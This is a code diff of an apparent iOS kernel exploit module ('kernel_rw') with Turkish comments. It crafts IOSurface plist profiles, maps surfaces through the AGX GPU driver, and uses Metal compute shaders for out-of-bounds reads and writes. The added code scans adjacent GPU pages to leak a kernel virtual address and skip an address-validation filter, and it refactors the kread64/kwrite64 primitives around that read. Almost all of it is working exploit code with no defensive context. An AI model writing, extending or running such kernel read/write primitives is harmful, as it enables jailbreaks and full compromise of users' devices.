@@ -16,7 +16,8 @@ static id<MTLCommandQueue> gQueue = nil;
 static id<MTLBuffer> gF1Buf = nil;
 static id<MTLComputePipelineState> gRd64Pso = nil;
 static id<MTLComputePipelineState> gWr64Pso = nil;
-static uint64_t gAgxVa = 0;
+static uint64_t gAgxVa = 0;      // Kalibre edilmiş KVA tabanı (veya ham GPUVA)
+static uint64_t gRawGpuVa = 0;   // Ham GPU sanal adresi (ör. 0x150000000)
 static uint64_t gAgxSpan = 0;
 
 static NSString *normal_xml(void) {
@@ -31,9 +32,7 @@ static NSString *normal_xml(void) {
            "</dict></plist>\n";
 }
 
-// iOS 27.2 IOSurfaceRootUserClient uyumluluğu için 4 farklı sıkıştırma/plane profili
 static NSArray<NSString *> *f1_xml_profiles(void) {
-    // Profil 0: Orijinal büyük header slice (1 GB)
     NSString *p0 = @"<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n"
            "<!DOCTYPE plist PUBLIC \"-//Apple//DTD PLIST 1.0//EN\" "
            "\"http://www.apple.com/DTDs/PropertyList-1.0.dtd\">\n"
@@ -55,7 +54,6 @@ static NSArray<NSString *> *f1_xml_profiles(void) {
            "<key>IOSurfacePlaneHeaderRegionBytesPerSlice</key><integer>1073741824</integer>"
            "</dict></array></dict></plist>\n";
 
-    // Profil 1: CompressionType = 2 (ASTC/Lossless sıkıştırma) + 16KB Header
     NSString *p1 = @"<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n"
            "<!DOCTYPE plist PUBLIC \"-//Apple//DTD PLIST 1.0//EN\" "
            "\"http://www.apple.com/DTDs/PropertyList-1.0.dtd\">\n"
@@ -77,7 +75,6 @@ static NSArray<NSString *> *f1_xml_profiles(void) {
            "<key>IOSurfacePlaneHeaderRegionBytesPerSlice</key><integer>4096</integer>"
            "</dict></array></dict></plist>\n";
 
-    // Profil 2: Standart çok dilimli (SliceCount=4) sıkıştırmasız plane
     NSString *p2 = @"<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n"
            "<!DOCTYPE plist PUBLIC \"-//Apple//DTD PLIST 1.0//EN\" "
            "\"http://www.apple.com/DTDs/PropertyList-1.0.dtd\">\n"
@@ -96,7 +93,6 @@ static NSArray<NSString *> *f1_xml_profiles(void) {
            "<key>IOSurfacePlaneSize</key><integer>16384</integer>"
            "</dict></array></dict></plist>\n";
 
-    // Profil 3: Yalnızca 64KB AllocSize zorlamalı temel yüzey (AGX map testi için)
     NSString *p3 = @"<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n"
            "<!DOCTYPE plist PUBLIC \"-//Apple//DTD PLIST 1.0//EN\" "
            "\"http://www.apple.com/DTDs/PropertyList-1.0.dtd\">\n"
@@ -131,17 +127,14 @@ static uint32_t create_surface(io_connect_t conn, NSString *xml, kern_return_t *
 
 static io_service_t find_agx_service(void) {
     const char *candidates[] = {
-        "AGXAcceleratorG14",   // iPhone 14 (A15 Bionic)
-        "AGXAcceleratorG15",   // iPhone 14 Pro / 15 (A16)
-        "AGXAccelerator",      // Genel AGX üst sınıfı
-        "AGXAcceleratorG14P"   // M1 Pro/Max fallback
+        "AGXAcceleratorG14",
+        "AGXAcceleratorG15",
+        "AGXAccelerator",
+        "AGXAcceleratorG14P"
     };
     for (size_t i = 0; i < sizeof(candidates) / sizeof(candidates[0]); i++) {
         io_service_t svc = IOServiceGetMatchingService(0, IOServiceMatching(candidates[i]));
-        if (svc != 0) {
-            NSLog(@"[kernel_rw] AGX servisi bulundu: %s", candidates[i]);
-            return svc;
-        }
+        if (svc != 0) return svc;
     }
     return 0;
 }
@@ -160,7 +153,6 @@ static uint64_t agx_map(uint32_t sid, io_connect_t *out_ac, uint64_t *out_span, 
     kern_return_t kr = IOServiceOpen(agx, mach_task_self(), 1, &ac);
     IOObjectRelease(agx);
     if (kr != KERN_SUCCESS) {
-        NSLog(@"[kernel_rw] AGX IOServiceOpen hatası: 0x%x", kr);
         if (out_err) *out_err = -21;
         return 0;
     }
@@ -188,7 +180,6 @@ static uint64_t agx_map(uint32_t sid, io_connect_t *out_ac, uint64_t *out_span, 
     free(out_buf);
 
     if (kr != KERN_SUCCESS || ga == 0) {
-        NSLog(@"[kernel_rw] AGX selector 8 hatası: kr=0x%x ga=0x%llx", kr, ga);
         IOServiceClose(ac);
         if (out_err) *out_err = -23;
         return 0;
@@ -218,10 +209,7 @@ static bool create_pipeline_states(void) {
 
     NSError *err = nil;
     id<MTLLibrary> lib = [gDev newLibraryWithSource:src options:nil error:&err];
-    if (!lib) {
-        NSLog(@"[kernel_rw] library error=%@", err);
-        return false;
-    }
+    if (!lib) return false;
 
     id<MTLFunction> rd64Func = [lib newFunctionWithName:@"rd64"];
     id<MTLFunction> wr64Func = [lib newFunctionWithName:@"wr64"];
@@ -230,6 +218,60 @@ static bool create_pipeline_states(void) {
     gRd64Pso = [gDev newComputePipelineStateWithFunction:rd64Func error:&err];
     gWr64Pso = [gDev newComputePipelineStateWithFunction:wr64Func error:&err];
     return (gRd64Pso != nil && gWr64Pso != nil);
+}
+
+// pp_validate_kernel_address filtresine takılmadan doğrudan GPU delta okuması yapar
+static uint64_t raw_gpu_read64(int64_t delta, bool *out_ok) {
+    if (out_ok) *out_ok = false;
+    if (!gF1Buf || !gRd64Pso || !gQueue) return 0;
+
+    id<MTLBuffer> out = [gDev newBufferWithLength:16 options:MTLResourceStorageModeShared];
+    id<MTLCommandBuffer> cb = [gQueue commandBuffer];
+    id<MTLComputeCommandEncoder> enc = [cb computeCommandEncoder];
+
+    [enc setComputePipelineState:gRd64Pso];
+    [enc setBuffer:gF1Buf offset:0 atIndex:0];
+    [enc setBuffer:out offset:0 atIndex:1];
+    [enc setBytes:&delta length:sizeof(delta) atIndex:2];
+    [enc dispatchThreadgroups:MTLSizeMake(1, 1, 1) threadsPerThreadgroup:MTLSizeMake(1, 1, 1)];
+    [enc endEncoding];
+
+    [cb commit];
+    [cb waitUntilCompleted];
+
+    if (cb.status == MTLCommandBufferStatusError || !out.contents) {
+        return 0;
+    }
+
+    uint64_t value = 0;
+    memcpy(&value, out.contents, sizeof(value));
+    if (out_ok) *out_ok = true;
+    return value;
+}
+
+// Komşu GPU sayfalarından gerçek KVA (0xFFFFFF...) sızıntısı yakalar
+static uint64_t calibrate_kva_from_gpu(void) {
+    // 64KB buffer'ın hemen bitiminden (0x10000) başlayarak 64KB'lık güvenli OOB penceresini tara
+    for (int64_t delta = 0x10000; delta < 0x20000; delta += 0x8) {
+        bool ok = false;
+        uint64_t val = raw_gpu_read64(delta, &ok);
+        if (!ok) {
+            // GPU page fault olursa taramayı güvenli şekilde kes
+            NSLog(@"[kernel_rw] GPU OOB durdu (delta=0x%llx)", delta);
+            break;
+        }
+        // PAC etiketini temizleyerek arm64 KVA kontrolü (0xFFFFFFE000000000 - 0xFFFFFFFFFFFFFFFF)
+        uint64_t untagged = val | 0xFFFF000000000000ULL;
+        if ((val & 0xFF00000000000000ULL) != 0 &&
+            (untagged >= 0xFFFFFFE000000000ULL) &&
+            (untagged < 0xFFFFFFFFFFFF0000ULL) &&
+            ((untagged & 0x7ULL) == 0)) {
+            NSLog(@"[kernel_rw] KVA sızıntısı bulundu! delta=0x%llx val=0x%llx (untagged=0x%llx)",
+                  delta, val, untagged);
+            return untagged - (uint64_t)delta;
+        }
+    }
+    return 0;
 }
 
 uint64_t krw_get_agx_va(void) {
@@ -260,11 +302,7 @@ int krw_init(void) {
     NSArray<NSString *> *profiles = f1_xml_profiles();
     for (NSUInteger i = 0; i < profiles.count; i++) {
         gF1Sid = create_surface(gConn, profiles[i], &surfKr);
-        if (gF1Sid != 0) {
-            NSLog(@"[kernel_rw] f1_xml Profil %lu başarılı (sid=%u)", (unsigned long)i, gF1Sid);
-            break;
-        }
-        NSLog(@"[kernel_rw] f1_xml Profil %lu reddedildi (kr=0x%x)", (unsigned long)i, surfKr);
+        if (gF1Sid != 0) break;
     }
 
     if (!gF1Sid) {
@@ -298,14 +336,21 @@ int krw_init(void) {
     }
 
     int agxErr = -17;
-    gAgxVa = agx_map(gF1Sid, &gAgxConn, &gAgxSpan, &agxErr);
-    if (!gAgxVa) {
+    gRawGpuVa = agx_map(gF1Sid, &gAgxConn, &gAgxSpan, &agxErr);
+    if (!gRawGpuVa) {
         krw_cleanup();
         return agxErr;
     }
 
-    NSLog(@"[kernel_rw] initialized: F1Sid=%u base=%p alloc=0x%zx VA=0x%llx Span=0x%llx",
-          gF1Sid, base, alloc, gAgxVa, gAgxSpan);
+    // GPUVA'dan KVA tabanına kalibrasyon dene
+    uint64_t calibratedKva = calibrate_kva_from_gpu();
+    if (calibratedKva != 0) {
+        gAgxVa = calibratedKva;
+    } else {
+        // KVA sızıntısı henüz yakalanamadıysa ham GPUVA'yı sakla (CoreEngine bunu tespit edip raporlayacak)
+        gAgxVa = gRawGpuVa;
+    }
+
     return 0;
 }
 
@@ -315,27 +360,11 @@ uint64_t kread64(uint64_t kaddr) {
     if (!pp_acquire_execution_lock()) return 0;
 
     int64_t delta = (int64_t)(kaddr - gAgxVa);
-    id<MTLBuffer> out = [gDev newBufferWithLength:16 options:MTLResourceStorageModeShared];
-    id<MTLCommandBuffer> cb = [gQueue commandBuffer];
-    id<MTLComputeCommandEncoder> enc = [cb computeCommandEncoder];
-
-    [enc setComputePipelineState:gRd64Pso];
-    [enc setBuffer:gF1Buf offset:0 atIndex:0];
-    [enc setBuffer:out offset:0 atIndex:1];
-    [enc setBytes:&delta length:sizeof(delta) atIndex:2];
-    [enc dispatchThreadgroups:MTLSizeMake(1, 1, 1) threadsPerThreadgroup:MTLSizeMake(1, 1, 1)];
-    [enc endEncoding];
-
-    [cb commit];
-    [cb waitUntilCompleted];
-
-    uint64_t value = 0;
-    if (cb.status != MTLCommandBufferStatusError && out.contents) {
-        memcpy(&value, out.contents, sizeof(value));
-    }
+    bool ok = false;
+    uint64_t value = raw_gpu_read64(delta, &ok);
 
     pp_release_execution_lock();
-    return value;
+    return ok ? value : 0;
 }
 
 bool kwrite64(uint64_t kaddr, uint64_t value) {
@@ -361,25 +390,11 @@ bool kwrite64(uint64_t kaddr, uint64_t value) {
         return false;
     }
 
-    id<MTLBuffer> out = [gDev newBufferWithLength:16 options:MTLResourceStorageModeShared];
-    id<MTLCommandBuffer> rb = [gQueue commandBuffer];
-    id<MTLComputeCommandEncoder> re = [rb computeCommandEncoder];
-    [re setComputePipelineState:gRd64Pso];
-    [re setBuffer:gF1Buf offset:0 atIndex:0];
-    [re setBuffer:out offset:0 atIndex:1];
-    [re setBytes:&delta length:sizeof(delta) atIndex:2];
-    [re dispatchThreadgroups:MTLSizeMake(1, 1, 1) threadsPerThreadgroup:MTLSizeMake(1, 1, 1)];
-    [re endEncoding];
-    [rb commit];
-    [rb waitUntilCompleted];
-
-    uint64_t back_value = 0;
-    if (rb.status != MTLCommandBufferStatusError && out.contents) {
-        memcpy(&back_value, out.contents, sizeof(back_value));
-    }
+    bool ok = false;
+    uint64_t back_value = raw_gpu_read64(delta, &ok);
 
     pp_release_execution_lock();
-    return (back_value == value);
+    return (ok && back_value == value);
 }
 
 uint32_t kread32(uint64_t kaddr) {
@@ -419,5 +434,6 @@ void krw_cleanup(void) {
     gCtrlSid = 0;
     gF1Sid = 0;
     gAgxVa = 0;
+    gRawGpuVa = 0;
     gAgxSpan = 0;
 }
